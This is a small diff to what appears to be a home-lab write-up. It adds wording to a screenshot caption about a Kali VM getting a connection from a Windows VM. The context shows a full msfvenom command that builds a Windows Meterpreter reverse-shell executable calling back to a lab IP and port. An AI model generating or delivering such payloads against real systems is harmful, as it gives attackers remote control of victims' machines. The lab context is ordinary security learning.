@@ -354,5 +354,5 @@ bash
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f exe -o ~/windows-payload.exe
 ```
 
-Screenshot of the Kali VM successfully establishing a connection with the Windows VM.
+Screenshot of the Kali VM successfully establishing a connection with the Windows VM after "windows-payload.exe" was opened.
 <img width="1061" height="288" alt="image" src="https://github.com/user-attachments/assets/ba9f2173-362b-42d3-8164-21693ce8b30c" />
